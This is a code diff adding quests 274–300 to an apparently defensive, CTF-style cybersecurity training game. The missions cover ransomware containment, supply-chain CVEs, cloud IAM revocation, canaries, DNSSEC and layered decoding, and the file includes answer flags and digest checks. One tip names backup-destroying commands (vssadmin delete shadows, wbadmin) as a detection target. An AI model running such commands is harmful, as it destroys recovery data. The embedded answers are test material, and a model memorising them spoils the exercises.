+    'Run: cat /var/log/ransomware_edr.log', 'cat',
+    'Alerting on MITRE T1490 (vssadmin delete shadows / lvremove / wbadmin) catches ransomware seconds BEFORE mass encryption!',
+    { category: 'Forensics' }),
+
+  makeQuest(274, 'hard', 'Ransomware Containment', 'SOC Defense #02: Live Infected POS Host Isolation',
+    '[⚡ LIVE ACTION] Stop the active ransomware burst reported in "/var/log/ransomware_edr.log" from spreading across the store LAN by isolating the host LIVE via "isolate pos-store-01"!',
+    ['fs{isolated_pos_store_01}'],
+    'Execute live command: isolate pos-store-01', 'isolate',
+    'Immediate network isolation stops SMB/SSH lateral spread while keeping volatile memory intact for investigators.',
+    { category: 'Forensics', missionType: 'live-action', actionPatterns: ['^isolate\\s+pos-store-01$'], actionExample: 'isolate pos-store-01' }),
+
+  makeQuest(275, 'hard', 'Ransomware Recovery', 'SOC Defense #03: Live Offline Immutable Backup Verification',
+    '[⚡ LIVE ACTION] Verify cryptographic SHA-256 restore integrity on your air-gapped offline backup snapshots LIVE via "patch backup verify-offline"!',
+    ['fs{patch_backup_verify}'],
+    'Execute live command: patch backup verify-offline', 'patch',
+    'Untested backups fail during emergencies — periodic offline restore drills defeat ransomware extortion 100%.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+backup\\s+verify-offline$'], actionExample: 'patch backup verify-offline' }),
+
+  makeQuest(276, 'hard', 'Supply Chain SBOM', 'SOC Defense #04: CycloneDX SBOM Critical CVE Hunt',
+    '[FORENSICS LAB] Inspect "/opt/app/sbom.json" via "cat /opt/app/sbom.json" — locate the critical CVSS 9.1 vulnerable dependency (CVE-2026-44102) and submit its FS{...} flag!',
+    ['fs{sbom_cve_44102}', 'cve-2026-44102'],
+    'Run: cat /opt/app/sbom.json', 'cat',
+    'Maintaining up-to-date CycloneDX SBOMs lets defenders pinpoint exposed dependencies in minutes during zero-day disclosures.',
+    { category: 'Forensics' }),
+
+  makeQuest(277, 'hard', 'Supply Chain Patching', 'SOC Defense #05: Live Vulnerable Dependency Upgrade',
+    '[⚡ LIVE ACTION] Upgrade "xml-parse-lite" from vulnerable 1.2.0 to patched 1.4.2 and re-lock integrity hashes LIVE via "patch deps upgrade-safe"!',
+    ['fs{patch_deps_safe}'],
+    'Execute live command: patch deps upgrade-safe', 'patch',
+    'Automated dependency pinning + vulnerability scanning closes supply-chain CVEs rapidly.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+deps\\s+upgrade-safe$'], actionExample: 'patch deps upgrade-safe' }),
+
+  makeQuest(278, 'hard', 'Cloud IAM Forensics', 'SOC Defense #06: CloudTrail IAM Privilege Escalation Hunt',
+    '[FORENSICS LAB] Inspect "/opt/cloud/cloudtrail.json" via "cat /opt/cloud/cloudtrail.json" — catch dev-ci-bot attaching AdministratorAccess from 203.0.113.177 and submit its auditFlag!',
+    ['fs{cloudtrail_iam_177}'],
+    'Run: cat /opt/cloud/cloudtrail.json', 'cat',
+    'Alerting on iam:AttachUserPolicy, CreateAccessKey, and AssumeRole anomalies catches cloud account takeovers immediately.',
+    { category: 'Forensics' }),
+
+  makeQuest(279, 'hard', 'Cloud IAM Containment', 'SOC Defense #07: Live Compromised CI IAM Session Revocation',
+    '[⚡ LIVE ACTION] Revoke the compromised dev-ci-bot IAM credentials and strip unauthorized AdministratorAccess LIVE via "patch iam revoke-session"!',
+    ['fs{patch_iam_revoke}'],
+    'Execute live command: patch iam revoke-session', 'patch',
+    'Applying an explicit DenyAll policy + revoking temporary STS sessions cuts compromised cloud tokens immediately.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+iam\\s+revoke-session$'], actionExample: 'patch iam revoke-session' }),
+
+  makeQuest(280, 'hard', 'Active Defense // Canary', 'SOC Defense #08: Honeypot Canary Tripwire Investigation',
+    '[FORENSICS LAB] Inspect "/var/log/canary.log" via "cat /var/log/canary.log" — a zero-false-positive decoy file caught internal reconnaissance by svc_temp! Submit its FS{...} flag!',
+    ['fs{canary_tripwire_91}'],
+    'Run: cat /var/log/canary.log', 'cat',
+    'Canary tokens and decoy files produce zero-false-positive alerts the instant an intruder browses sensitive directories.',
+    { category: 'Forensics' }),
+
+  makeQuest(281, 'hard', 'Active Defense // Canary', 'SOC Defense #09: Live Canary Tripwire Deployment',
+    '[⚡ LIVE ACTION] Deploy decoy credential & document canary tripwires across internal file shares LIVE via "patch canary deploy"!',
+    ['fs{patch_canary_deploy}'],
+    'Execute live command: patch canary deploy', 'patch',
+    'Ethical deception (canary tokens on your own infrastructure) catches unauthorized lateral movement early without ever hacking back.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+canary\\s+deploy$'], actionExample: 'patch canary deploy' }),
+
+  makeQuest(282, 'hard', 'Zero-Trust PKI', 'SOC Defense #10: Live Mutual-TLS Internal CA Rotation',
+    '[⚡ LIVE ACTION] Rotate internal service-mesh mTLS certificates with short 24-hour lifetimes LIVE via "patch mtls rotate-ca"!',
+    ['fs{patch_mtls_rotate}'],
+    'Execute live command: patch mtls rotate-ca', 'patch',
+    'Short-lived mTLS certificates limit blast radius if a single microservice node is ever compromised.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+mtls\\s+rotate-ca$'], actionExample: 'patch mtls rotate-ca' }),
+
+  makeQuest(283, 'hard', 'Supply Chain Containers', 'SOC Defense #11: Live Cosign Container Image Signature Enforcement',
+    '[⚡ LIVE ACTION] Enforce cryptographic image signature verification (Sigstore Cosign) so unsigned containers cannot deploy LIVE via "patch container cosign"!',
+    ['fs{patch_container_cosign}'],
+    'Execute live command: patch container cosign', 'patch',
+    'Verifying container image signatures in admission controllers blocks poisoned registry images completely.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+container\\s+cosign$'], actionExample: 'patch container cosign' }),
+
+  makeQuest(284, 'hard', 'Cloud IAM Defense', 'SOC Defense #12: Live CloudTrail Escalation IP Block',
+    '[⚡ LIVE ACTION] Block the unauthorized IAM escalation source IP from "/opt/cloud/cloudtrail.json" (203.0.113.177) LIVE via "ufw deny from 203.0.113.177"!',
+    ['fs{blocked_cloud_177}'],
+    'Step 1: cat /opt/cloud/cloudtrail.json  |  Step 2: ufw deny from 203.0.113.177', 'ufw',
+    'Pairing IAM credential revocation with immediate IP containment stops rapid API replay loops.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^(ufw\\s+deny\\s+(from\\s+)?|nft\\s+drop\\s+|block-ip\\s+)203\\.0\\.113\\.177\\b'], actionExample: 'ufw deny from 203.0.113.177' }),
+
+  makeQuest(285, 'hard', 'SOC & Crypto', 'SOC Defense #13: Ransomware Note Double-Cipher IOC Recovery',
+    `[CRYPTO LAB] Analyst captured an obfuscated campaign marker in ransomware telemetry (Vigenere key "DEFEND" over plaintext): "${vigenereEnc('PROTECTTHEPEOPLE', 'DEFEND')}". Decrypt offline via "vigenere-dec DEFEND <text>"!`,
+    ['protectthepeople', 'fs{protectthepeople}'],
+    'Run: vigenere-dec DEFEND <ciphertext>', 'vigenere-dec',
+    'Offline cryptanalysis extracts campaign identifiers cleanly to share with national CERTs and malware trackers.',
+    { category: 'Crypto' }),
+
+  makeQuest(286, 'hard', 'Web & CVSS Triage', 'SOC Defense #14: Critical Cloud IAM Takeover CVSS Scoring',
+    '[BOUNTY LOGIC] Score an unauthenticated Cloud CI token leak granting full admin account takeover ("cvss AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H") and submit the exact Base Score!',
+    ['10.0', '10', '10.0 critical'],
+    'Run: cvss AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H', 'cvss',
+    'Critical 10.0 infrastructure findings require immediate P0 emergency response and executive mobilization.',
+    { category: 'Web' }),
+
+  /* --- 14 NEW ELITE MISSIONS (287 - 300): Sovereign Cyber Defense, Lawful Attribution & 300/300 White-Hat Capstone --- */
+  makeQuest(287, 'elite', 'Sovereign DNS Defense', 'Sovereign Shield #01: DNSSEC Zone Verification Hunt',
+    '[OSINT/DNS LAB] Query "dig gov-portal.fs.local" to verify its DNSSEC DS record protecting citizens from DNS cache poisoning, and submit its FS{...} flag!',
+    ['fs{gov_dnssec_44102}'],
+    'Run: dig gov-portal.fs.local and read the DS record.', 'dig',
+    'DNSSEC cryptographically signs DNS answers so attackers cannot silently redirect public portal traffic to spoofed IPs.',
+    { category: 'OSINT' }),
+
+  makeQuest(288, 'elite', 'Sovereign DNS Defense', 'Sovereign Shield #02: Live DNSSEC Sovereign Zone Signing',
+    '[⚡ LIVE ACTION] Sign public government & enterprise DNS zones cryptographically against cache poisoning LIVE via "patch dns dnssec-sign"!',
+    ['fs{patch_dns_dnssec}'],
+    'Execute live command: patch dns dnssec-sign', 'patch',
+    'DNSSEC + CAA + HSTS Preload form the gold-standard trust triad for national and financial domains.',
+    { category: 'OSINT', missionType: 'live-action', actionPatterns: ['^patch\\s+dns\\s+dnssec-sign$'], actionExample: 'patch dns dnssec-sign' }),
+
+  makeQuest(289, 'elite', 'Kernel Runtime Defense', 'Sovereign Shield #03: Live eBPF Runtime Syscall Containment',
+    '[⚡ LIVE ACTION] Enforce kernel-level eBPF runtime security policies (blocking unexpected container execve & privilege escalation) LIVE via "patch ebpf enforce-policy"!',
+    ['fs{patch_ebpf_enforce}'],
+    'Execute live command: patch ebpf enforce-policy', 'patch',
+    'eBPF runtime monitors (Falco/Tetragon/Cilium) block kernel-level intrusion behaviors with near-zero CPU overhead.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+ebpf\\s+enforce-policy$'], actionExample: 'patch ebpf enforce-policy' }),
+
+  makeQuest(290, 'elite', 'Post-Quantum VPN', 'Sovereign Shield #04: Live Post-Quantum Hybrid VPN Upgrade',
+    '[⚡ LIVE ACTION] Harden national & remote analyst WireGuard tunnels with hybrid pre-shared Post-Quantum keys LIVE via "patch vpn pqc-hybrid"!',
+    ['fs{patch_vpn_pqc}'],
+    'Execute live command: patch vpn pqc-hybrid', 'patch',
+    'Hybrid post-quantum VPN key exchange protects sensitive government and forensic traffic from future quantum decryption.',
+    { category: 'Crypto', missionType: 'live-action', actionPatterns: ['^patch\\s+vpn\\s+pqc-hybrid$'], actionExample: 'patch vpn pqc-hybrid' }),
+
+  makeQuest(291, 'elite', 'Web Trust Triad', 'Sovereign Shield #05: Live HSTS Preload List Enrollment',
+    '[⚡ LIVE ACTION] Enforce browser-baked HTTPS-only connections (zero first-visit HTTP downgrade window) LIVE via "patch nginx hsts-preload"!',
+    ['fs{patch_hsts_preload}'],
+    'Execute live command: patch nginx hsts-preload', 'patch',
+    'HSTS Preload guarantees browsers never make even a single unencrypted HTTP request to critical portals.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+nginx\\s+hsts-preload$'], actionExample: 'patch nginx hsts-preload' }),
+
+  makeQuest(292, 'elite', 'Zero-Trust Identity', 'Sovereign Shield #06: Live Hardware Passkey Admin Lock',
+    '[⚡ LIVE ACTION] Require phishing-resistant hardware FIDO2 keys for every admin console and production SSH bastion LIVE via "patch auth hardware-only"!',
+    ['fs{patch_auth_hwonly}'],
+    'Execute live command: patch auth hardware-only', 'patch',
+    'Hardware-only admin authentication eliminates credential-stuffing and AiTM phishing takeovers at the root.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+auth\\s+hardware-only$'], actionExample: 'patch auth hardware-only' }),
+
+  makeQuest(293, 'elite', 'Lawful DFIR Attribution', 'Sovereign Shield #07: Anti-Scam Multi-Email Correlation Digest',
+    '[ELITE DFIR] Correlate the 2 scammer IPs from "mail-inspect phishing_gov.eml" (203.0.113.211) and "mail-inspect scam_bank.eml" (198.51.100.144): run "hash 203.0.113.211:198.51.100.144" and submit the first 10 hex chars!',
+    ['__HASH_Q293__'],
+    'Inspect both .eml files, then run: hash 203.0.113.211:198.51.100.144 -> first 10 hex chars!', 'mail-inspect',
+    'Linking infrastructure across multiple phishing campaigns enables law enforcement to dismantle entire scam operations.',
+    { category: 'Forensics', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(294, 'elite', 'Lawful DFIR Attribution', 'Sovereign Shield #08: Multi-Layer Persistence Correlation',
+    '[ELITE DFIR] Correlate all 3 persistence artifacts discovered on workstation-01 (cron 4444, systemd rogue-sync.timer, /etc/ld.so.preload): run "hmac persist-audit 4444:rogue-sync:ldpreload" and submit the first 10 hex chars!',
+    ['__HMAC_Q294__'],
+    'Run: hmac persist-audit 4444:rogue-sync:ldpreload -> first 10 hex chars!', 'hmac',
+    'Thorough incident eradication always audits cron, systemd timers, SSH keys, sudoers, webshells, AND ld.so.preload together.',
+    { category: 'Forensics', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(295, 'elite', 'Enterprise Cloud Defense', 'Sovereign Shield #09: SBOM + CloudTrail Incident Seal',
+    '[ELITE SOC] Combine the vulnerable SBOM CVE ("cat /opt/app/sbom.json" -> CVE-2026-44102) and CloudTrail escalation IP ("cat /opt/cloud/cloudtrail.json" -> 203.0.113.177): run "hash CVE-2026-44102:203.0.113.177" and submit the first 10 hex chars!',
+    ['__HASH_Q295__'],
+    'Check sbom.json & cloudtrail.json, then run: hash CVE-2026-44102:203.0.113.177 -> first 10 hex chars!', 'hash',
+    'Correlating application CVEs with cloud IAM audit logs connects initial entry to post-exploitation privilege escalation.',
+    { category: 'Forensics', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(296, 'elite', 'Ransomware Defense Boss', 'Sovereign Shield #10: Ransomware T1490 + Canary Correlation',
+    '[ELITE DFIR] Combine the ransomware tactic from "cat /var/log/ransomware_edr.log" (T1490) with the canary tripwire source from "cat /var/log/canary.log" (10.10.25.91): run "hmac T1490 10.10.25.91" and submit the first 10 hex chars!',
+    ['__HMAC_Q296__'],
+    'Check ransomware_edr.log & canary.log, then run: hmac T1490 10.10.25.91 -> first 10 hex chars!', 'hmac',
+    'Combining behavioral EDR alerts (T1490) with zero-false-positive canary tripwires stops ransomware before data loss.',
+    { category: 'Forensics', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(297, 'elite', 'DDoS & Gov Portal Boss', 'Sovereign Shield #11: National Portal Availability Seal',
+    '[ELITE WEB/NET] Combine the DDoS flood IP ("cat /var/log/nginx/ddos.log" -> 198.51.100.200) with the gov-portal DNSSEC key tag ("dig gov-portal.fs.local" -> 44102): run "hash 198.51.100.200:44102" and submit the first 10 hex chars!',
+    ['__HASH_Q297__'],
+    'Check ddos.log & dig gov-portal.fs.local, then run: hash 198.51.100.200:44102 -> first 10 hex chars!', 'hash',
+    'Protecting public services demands both availability resilience (DDoS/SYN cookies) and cryptographic integrity (DNSSEC/CAA/FIM).',
+    { category: 'Web', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(298, 'elite', 'Ethical Crypto Boss', 'Sovereign Shield #12: 4-Stage CERT Intelligence Envelope',
+    `[ELITE CRYPTO] Unwrap this offline CERT advisory sealed with Base64 -> Hex -> ROT13 -> Rev: "${b64(hex(caesar(rev('FS{DEFEND_CITIZENS_298}'), 13)))}"! Chain: b64dec -> hex2txt -> rot13 -> rev!`,
+    ['fs{defend_citizens_298}'],
+    'Chain: b64dec <blob> -> hex2txt <out> -> rot13 <out> -> rev <out>', 'autodecode',
+    'Practicing multi-layer offline decoding equips analysts to dissect real threat intelligence payloads safely.',
+    { category: 'Crypto', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(299, 'elite', 'Ethical Crypto Boss', 'Sovereign Shield #13: JWT + Repeating-Key XOR National Seal',
+    `[ELITE CRYPTO] Decode this signed sovereign CERT JWT via "jwtdec" then decrypt "cipher_hex" with "xor SHIELD <hex>": "${b64url({ alg: 'EdDSA', org: 'CERT-DEFENSE' })}.${b64url({ op: 'CTF-299', cipher_hex: xorKeyHex('FS{GUARD_THE_NATION_299}', 'SHIELD') })}.verified"!`,
+    ['fs{guard_the_nation_299}'],
+    'Chain: jwtdec <jwt> -> xor SHIELD <cipher_hex>', 'jwtdec',
+    'Combining structured token analysis with stream decryption validates end-to-end white-hat readiness.',
+    { category: 'Crypto', difficultyFeel: 'Apex Boss' }),
+
+  makeQuest(300, 'elite', 'Grandmaster Finale // Ethical Defender', 'SOVEREIGN WHITE-HAT CAPSTONE (300/300): Defender of People & Nation',
+    `[🏆 FINAL BOSS 300/300] You have trained strictly in ethical defense across all 9 CTF Categories, Anti-Scam Protection, National Portal Hardening, Ransomware Containment & Lawful DFIR! Unwrap the 4-layer Sovereign Defender Seal: "${b32(xorKeyHex(rev(atbash('FS{WHITEHAT_DEFENDER_300}')), 'HERO'))}" (b32dec -> xor HERO -> rev -> atbash) to claim RANK 9 CISO GRANDMASTER & FULL UNRESTRICTED WORLD ACCESS!`,
+    ['fs{whitehat_defender_300}', 'whitehat_defender_300'],
+    'Chain: b32dec <seal> -> xor HERO <out> -> rev <out> -> atbash <out> -> flag FS{WHITEHAT_DEFENDER_300}', 'b32dec',
+    'CONGRATULATIONS, CISO GRANDMASTER WHITE-HAT! You conquered ALL 300/300 Ethical Cybersecurity Professional Missions (82,800 XP) — committed to protecting citizens, businesses, and national infrastructure against cybercriminals, scammers & ransomware!',
     { category: 'Crypto', difficultyFeel: 'Apex Boss' })
 ];
 
@@ -2889,10 +3349,16 @@ setDynamicDigest(244, sha256Hex('offset48-wrap4'), 10);
 setDynamicDigest(246, hmac256Hex('115200', '0xFF10'), 10);
 setDynamicDigest(247, sha256Hex('2022-3560-9042'), 10);
 setDynamicDigest(248, hmac256Hex('185.220.101.45', '4821:59'), 10);
+setDynamicDigest(259, sha256Hex('cert-phish-203.0.113.211'), 10);
+setDynamicDigest(293, sha256Hex('203.0.113.211:198.51.100.144'), 10);
+setDynamicDigest(294, hmac256Hex('persist-audit', '4444:rogue-sync:ldpreload'), 10);
+setDynamicDigest(295, sha256Hex('CVE-2026-44102:203.0.113.177'), 10);
+setDynamicDigest(296, hmac256Hex('T1490', '10.10.25.91'), 10);
+setDynamicDigest(297, sha256Hex('198.51.100.200:44102'), 10);
 
 /* ---------- Strict Self-Verification Suite (Sequence, Tiers, Action Regexes, Zero Leaks) ---------- */
-if (QUESTS.length !== 250) {
-  throw new Error(`Expected 250 quests, got ${QUESTS.length}`);
+if (QUESTS.length !== 300) {
+  throw new Error(`Expected 300 quests, got ${QUESTS.length}`);
 }
 const counts = { easy: 0, normal: 0, hard: 0, elite: 0 };
 const catCounts = {};
@@ -2913,8 +3379,8 @@ QUESTS.forEach((q, idx) => {
   totalXp += q.xp;
 });
 
-if (counts.easy !== 65 || counts.normal !== 75 || counts.hard !== 60 || counts.elite !== 50) {
-  throw new Error(`Tier count mismatch! Expected E:65 N:75 H:60 El:50, got ${JSON.stringify(counts)}`);
+if (counts.easy !== 75 || counts.normal !== 87 || counts.hard !== 74 || counts.elite !== 64) {
+  throw new Error(`Tier count mismatch! Expected E:75 N:87 H:74 El:64, got ${JSON.stringify(counts)}`);
 }
 
 const payload = {
